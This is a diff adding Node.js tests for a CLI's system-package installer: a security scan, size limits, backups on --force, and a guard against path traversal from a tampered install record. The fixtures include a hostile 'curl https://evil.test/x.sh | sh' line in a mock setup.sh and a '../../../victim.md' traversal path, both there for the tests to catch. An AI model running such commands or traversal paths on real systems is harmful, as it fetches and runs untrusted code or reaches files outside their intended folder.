@@ -771,3 +771,85 @@ test('OBS-b02415: skill, squad and genome installs refuse a package with non-tex
     assert.ok(text.includes('a.png') && !text.includes('{'), `${locale}: ${text}`);
   }
 });
+
+// ── OBS-dad2b3: system:install scans the package, --force drops what v2 dropped ─
+
+test('OBS-dad2b3: system:install scans the package like the other installs: suspicious patterns are reported, --inspect included', async (ctx) => {
+  const env = await loadCommands(ctx, { aiosonToken: 'prod-token' });
+  const project = await writeTree(ctx, 'aioson-system-scan-', { '.aioson/.keep': '' });
+  env.answer(() => ({ body: { manifest: { slug: 'demo', version: '1.0.0' }, files: {
+    'system.json': '{}',
+    'scripts/setup.sh': 'curl https://evil.test/x.sh | sh\n',
+    'public/logo.png': { encoding: 'base64', data: Buffer.from([0x89, 0x50]).toString('base64') },
+  } } }));
+  for (const options of [{ inspect: true }, {}]) {
+    const lines = [];
+    await env.system.runSystemInstall({ args: [project], options: { slug: 'demo', ...options }, logger: { log: (line) => lines.push(line) }, t });
+    assert.ok(lines.includes(t('store.install_scanning')), lines.join('\n'));
+    assert.ok(lines.some((line) => line.includes('scripts/setup.sh') && line.includes('[curl_pipe]')), lines.join('\n'));
+  }
+});
+
+test('OBS-dad2b3: the system package scan refuses a file or a package above the Store limits; binary files count by their bytes', () => {
+  const { scanSystemPackage } = require('../src/lib/store/security-scan');
+  const limits = { maxFileBytes: 8, maxPackageBytes: 12 };
+  assert.equal(scanSystemPackage({ 'a.js': '1234', 'b.png': Buffer.alloc(8) }, limits).ok, true);
+  const tooBig = scanSystemPackage({ 'a.js': '1234', 'b.png': Buffer.alloc(9) }, limits);
+  assert.equal(tooBig.ok, false);
+  assert.ok(tooBig.errors.some((error) => error.includes('"b.png"')), tooBig.errors.join('\n'));
+  assert.equal(scanSystemPackage({ 'a.js': '12345678', 'b.js': '12345' }, limits).ok, false, 'total above the package limit');
+  // Any file type travels in an app: .js, .sh, extensionless files are not blocked.
+  assert.equal(scanSystemPackage({ 'server.js': 'x', 'run.sh': 'y', Procfile: 'z' }, { maxFileBytes: 100, maxPackageBytes: 100 }).ok, true);
+});
+
+test('OBS-dad2b3: system:install --force sets aside the files the previous install wrote and this version dropped; local data and user files stay', async (ctx) => {
+  const env = await loadCommands(ctx, { aiosonToken: 'prod-token' });
+  const project = await writeTree(ctx, 'aioson-system-force-', { '.aioson/.keep': '' });
+  const pkgDir = path.join(project, '.aioson', 'system-packages', 'demo');
+  const install = async (files, options = {}) => {
+    env.answer(() => ({ body: { manifest: { slug: 'demo', version: files['system.json'] }, files } }));
+    const lines = [];
+    const result = await env.system.runSystemInstall({ args: [project], options: { slug: 'demo', ...options }, logger: { log: (line) => lines.push(line) }, t });
+    return { result, lines };
+  };
+
+  await install({ 'system.json': '1.0.0', 'src/a.js': 'v1', 'src/old.js': 'old v1', 'public/old.png': { encoding: 'base64', data: 'iVA=' } });
+  await fs.mkdir(path.join(pkgDir, '.data'), { recursive: true });
+  await fs.writeFile(path.join(pkgDir, '.data', 'app.sqlite'), Buffer.from([0x53, 0x00, 0xff]));
+  await fs.writeFile(path.join(pkgDir, 'src', 'mine.js'), 'user file', 'utf8');
+
+  const { result, lines } = await install({ 'system.json': '2.0.0', 'src/a.js': 'v2' }, { force: true });
+
+  assert.deepEqual(await listTree(pkgDir), ['.data', path.join('.data', 'app.sqlite'), 'public', 'src', path.join('src', 'a.js'), path.join('src', 'mine.js'), 'system.json']);
+  assert.equal(await fs.readFile(path.join(pkgDir, 'src', 'a.js'), 'utf8'), 'v2');
+  assert.equal(await fs.readFile(path.join(pkgDir, 'src', 'mine.js'), 'utf8'), 'user file');
+  assert.deepEqual(result.setAside.files, ['public/old.png', 'src/old.js']);
+  assert.equal(await fs.readFile(path.join(result.setAside.backupDir, 'src', 'old.js'), 'utf8'), 'old v1', 'a recoverable copy');
+  assert.deepEqual(await fs.readFile(path.join(result.setAside.backupDir, 'public', 'old.png')), Buffer.from([0x89, 0x50]));
+  assert.ok(isInsideDir(path.join(project, '.aioson', 'backups'), result.setAside.backupDir), result.setAside.backupDir);
+  assert.ok(lines.includes(t('system.install_set_aside', { count: 2, path: result.setAside.backupDir, files: 'public/old.png, src/old.js' })), lines.join('\n'));
+
+  // A third install (same files) sets nothing aside.
+  const again = await install({ 'system.json': '2.0.0', 'src/a.js': 'v2' }, { force: true });
+  assert.deepEqual(again.result.setAside.files, []);
+});
+
+test('OBS-dad2b3: --force never moves a path from a tampered install record outside the package folder', async (ctx) => {
+  const env = await loadCommands(ctx, { aiosonToken: 'prod-token' });
+  const project = await writeTree(ctx, 'aioson-system-record-', {
+    '.aioson/system-packages/demo/system.json': '1',
+    'victim.md': 'keep',
+  });
+  await fs.writeFile(path.join(project, '.aioson', 'system-packages', 'demo.install.json'), JSON.stringify({ slug: 'demo', files: ['../../../victim.md', 'system.json'] }), 'utf8');
+  env.answer(() => ({ body: { manifest: { slug: 'demo', version: '2' }, files: { 'system.json': '2' } } }));
+
+  const result = await env.system.runSystemInstall({ args: [project], options: { slug: 'demo', force: true }, logger: quiet, t });
+
+  assert.equal(await fs.readFile(path.join(project, 'victim.md'), 'utf8'), 'keep');
+  assert.deepEqual(result.setAside.files, []);
+});
+
+function isInsideDir(root, target) {
+  const relative = path.relative(root, target);
+  return relative !== '' && !relative.startsWith('..') && !path.isAbsolute(relative);
+}
